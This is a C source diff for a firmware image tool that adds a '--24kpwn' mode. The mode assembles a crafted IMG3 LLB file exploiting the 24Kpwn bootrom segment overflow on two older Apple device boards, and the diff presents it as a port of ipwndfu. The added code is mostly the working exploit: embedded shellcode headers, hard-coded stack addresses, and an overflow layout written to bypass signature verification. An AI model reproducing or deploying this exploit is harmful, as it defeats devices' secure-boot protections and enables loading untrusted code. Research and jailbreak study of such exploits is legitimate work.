@@ -1,5 +1,9 @@
 /* Container operations shared by IMG1, IMG2 and IMG3. */
 #include "container.h"
+#include "payloads/24kpwn_s5l8720.h"
+#include "payloads/24kpwn_s5l8720_srom.h"
+#include "payloads/24kpwn_s5l8920.h"
+#include "payloads/24kpwn_s5l8920_srom.h"
 #include "kcache.h"
 #include <ctype.h>
 #include <limits.h>
@@ -273,6 +277,28 @@ static int decrypt_hex(unsigned char *p, size_t n, const char *keyhex,
     return fail("encrypted payload requires a valid IV and AES key");
   return decrypt_bytes(p, n, key, key_size, iv);
 }
+static int encrypt_hex(unsigned char *p, size_t n, const char *keyhex,
+                       const char *ivhex) {
+  unsigned char key[32], iv[16];
+  size_t key_size = 0, iv_size = 0;
+  if (!keyhex || !ivhex || unhex(keyhex, key, &key_size, sizeof(key)) ||
+      unhex(ivhex, iv, &iv_size, sizeof(iv)) || iv_size != 16 ||
+      (key_size != 16 && key_size != 24 && key_size != 32) || n % 16)
+    return fail("encryption requires a valid IV and AES key and block input");
+  const EVP_CIPHER *cipher = key_size == 16   ? EVP_aes_128_cbc()
+                             : key_size == 24 ? EVP_aes_192_cbc()
+                                              : EVP_aes_256_cbc();
+  EVP_CIPHER_CTX *ctx = EVP_CIPHER_CTX_new();
+  int a = 0, z = 0,
+      ok = ctx && n <= INT_MAX &&
+           EVP_EncryptInit_ex(ctx, cipher, NULL, key, iv) &&
+           EVP_CIPHER_CTX_set_padding(ctx, 0) &&
+           EVP_EncryptUpdate(ctx, p, &a, p, (int)n) &&
+           EVP_EncryptFinal_ex(ctx, p + a, &z);
+  EVP_CIPHER_CTX_free(ctx);
+  return ok && a + z == (int)n ? 0 : fail("AES encryption failed");
+}
+
 static int derive_pseudo_gid(const Blob *b, const Image *m,
                              unsigned char clear[32]) {
   if (m->format != 3 || !m->encrypted)
@@ -691,6 +717,128 @@ static int container_pwnage(const char *source, const char *output) {
   return result;
 }
 
+/* Per-bootrom 24Kpwn parameters; srom is the embedded SecureROM slice. */
+typedef struct {
+  const char *board;
+  unsigned int base;
+  unsigned int stack_address;
+  const unsigned char *srom;
+  unsigned int srom_len;
+  const unsigned char *shellcode;
+  unsigned int shellcode_len;
+} K24Device;
+
+static const K24Device k24_devices[] = {
+    {"n88", 0x84000000, 0x84033ea4,
+     SROM_24KPWN_S5L8920, sizeof(SROM_24KPWN_S5L8920),
+     PAYLOAD_24KPWN_S5L8920, sizeof(PAYLOAD_24KPWN_S5L8920)},
+    {"n72", 0x22000000, 0x2202fe24,
+     SROM_24KPWN_S5L8720, sizeof(SROM_24KPWN_S5L8720),
+     PAYLOAD_24KPWN_S5L8720, sizeof(PAYLOAD_24KPWN_S5L8720)},
+};
+
+static const K24Device *k24_lookup(const char *board) {
+  for (unsigned int i = 0; i < sizeof(k24_devices) / sizeof(*k24_devices); i++)
+    if (!strcmp(board, k24_devices[i].board))
+      return &k24_devices[i];
+  return NULL;
+}
+
+/* 24Kpwn (0x24000 segment overflow). Port of ipwndfu image3_24Kpwn.exploit(). */
+static int container_24kpwn(const char *templatePath, const char *payloadPath,
+                            const char *output, const char *key, const char *iv,
+                            const char *board) {
+  const K24Device *dev = k24_lookup(board);
+  if (!dev)
+    return fail("unknown --24kpwn board (use n88 or n72)");
+  unsigned int shellcode_len = dev->shellcode_len;
+  Blob tb = {0}, raw = {0}, out = {0};
+  Image m;
+  if (read_blob(templatePath, &tb))
+    return 1;
+  int result = parse(&tb, &m);
+  if (!result && (m.format != 3 || m.name != 0x696c6c62))
+    result = fail("--24kpwn requires an IMG3 LLB template");
+  if (!result && read_blob(payloadPath, &raw))
+    result = 1;
+  if (!result && raw.n != m.size)
+    result = fail("--24kpwn payload size must equal the LLB DATA size");
+  if (!result)
+    result = encrypt_hex(raw.p, raw.n, key, iv);
+  if (result)
+    goto done;
+
+  /* SHSH only marks the end of the signed region; its signature is unused. */
+  size_t signed_size = rd(tb.p + 12);
+  if (20 + signed_size + 4 > tb.n ||
+      memcmp(tb.p + 20 + signed_size, "HSHS", 4)) {
+    result = fail("LLB template has no SHSH tag after its signed region");
+    goto done;
+  }
+  size_t overhead = (4 + 12 + 64 + 12 + 12) + shellcode_len;
+  if (0x24000 < overhead + 20 + signed_size + 12) {
+    result = fail("LLB signed region is too large for 24Kpwn");
+    goto done;
+  }
+  size_t padding = 0x24000 - overhead - (20 + signed_size + 12);
+  uint32_t shellcode_address =
+      dev->base + 1 + (uint32_t)(20 + signed_size + 12 + padding);
+
+  size_t data_off = m.off;
+  if (data_off < 20 || data_off + m.size > 20 + signed_size) {
+    result = fail("LLB DATA tag is not inside the signed region");
+    goto done;
+  }
+
+  out.n = 0x24200;
+  out.p = calloc(1, out.n);
+  if (!out.p) {
+    result = fail("out of memory");
+    goto done;
+  }
+  memcpy(out.p, "3gmI", 4);
+  wr(out.p + 4, 0x24200);
+  wr(out.p + 8, 0x241bc);
+  wr(out.p + 12, 0x23f88);
+  memcpy(out.p + 16, "blli", 4);
+  size_t at = 20;
+  memcpy(out.p + at, tb.p + 20, signed_size);
+  memcpy(out.p + at + (data_off - 20), raw.p, m.size);
+  at += signed_size;
+  memcpy(out.p + at, "PK42", 4);
+  wr(out.p + at + 4, (uint32_t)(12 + padding + shellcode_len + 4));
+  wr(out.p + at + 8, (uint32_t)(padding + shellcode_len + 4));
+  memcpy(out.p + at + 12 + padding, dev->shellcode, shellcode_len);
+  wr(out.p + at + 12 + padding + shellcode_len, shellcode_address);
+  at += 12 + padding + shellcode_len + 4;
+  /* Empty SHSH and CERT; 24Kpwn disables the check, so no signature. */
+  memcpy(out.p + at, "HSHS", 4);
+  wr(out.p + at + 4, 12 + 64);
+  wr(out.p + at + 8, 64);
+  at += 12 + 64;
+  memcpy(out.p + at, "TREC", 4);
+  wr(out.p + at + 4, 12);
+  wr(out.p + at + 8, 0);
+  at += 12;
+  /* Overflow tag: SecureROM slice and the overwritten stack slot. */
+  memcpy(out.p + at, "PK42", 4);
+  wr(out.p + at + 4, 12 + 512);
+  wr(out.p + at + 8, 512);
+  memcpy(out.p + at + 12, dev->srom, dev->srom_len);
+  wr(out.p + at + 12 + dev->srom_len, dev->stack_address);
+  at += 12 + 512;
+  if (at != out.n) {
+    result = fail("24Kpwn layout did not reach 0x24200");
+    goto done;
+  }
+  result = write_blob(output, out.p, out.n);
+done:
+  free(out.p);
+  free(raw.p);
+  free(tb.p);
+  return result;
+}
+
 static int container_pseudo_gid_key(const char *source) {
   Blob input = {0};
   Image image;
@@ -795,16 +943,22 @@ int container_cli(int argc, char **argv) {
   const char *source = argv[1];
   const char *output = argc > 2 && argv[2][0] != '-' ? argv[2] : NULL;
   const char *template = NULL, *key_hex = NULL, *iv_hex = NULL;
-  const char *unknown = NULL;
+  const char *unknown = NULL, *device = NULL;
   char combined_iv[33] = {0};
   int inspect = 0, raw = 0, compress = 0, decompress = 0;
-  int pseudo_gid = 0, legacy = 0, pwnage = 0;
+  int pseudo_gid = 0, legacy = 0, pwnage = 0, k24 = 0;
 
   for (int i = output ? 3 : 2; i < argc; i++) {
     if (!strcmp(argv[i], "--inspect"))
       inspect = 1;
     else if (!strcmp(argv[i], "--pwnage"))
       pwnage = 1;
+    else if (!strcmp(argv[i], "--24kpwn")) {
+      k24 = 1;
+      if (i + 1 == argc)
+        return cli_error("--24kpwn requires a board (n88 or n72)");
+      device = argv[++i];
+    }
     else if (!strcmp(argv[i], "--pseudo-gid"))
       pseudo_gid = 1;
     else if (!strcmp(argv[i], "-t") || !strcmp(argv[i], "--template")) {
@@ -850,7 +1004,7 @@ int container_cli(int argc, char **argv) {
       unknown = argv[i];
   }
 
-  if (inspect || template || pseudo_gid || pwnage) {
+  if (inspect || template || pseudo_gid || pwnage || k24) {
     if (unknown) {
       fprintf(stderr, "reimagine: unknown option: %s\n", unknown);
       return 1;
@@ -858,6 +1012,13 @@ int container_cli(int argc, char **argv) {
     if (legacy)
       return cli_error(
           "new container options cannot be combined with IMG3 tag options");
+  }
+  if (k24) {
+    if (!output || !template || !device || !key_hex || !iv_hex ||
+        inspect || raw || compress || decompress || pseudo_gid || pwnage)
+      return cli_error("--24kpwn <n88|n72> requires PAYLOAD OUTPUT "
+                       "-t TEMPLATE -iv IV -k KEY");
+    return container_24kpwn(template, source, output, key_hex, iv_hex, device);
   }
   if (pwnage) {
     if (!output || inspect || template || raw || compress || decompress ||
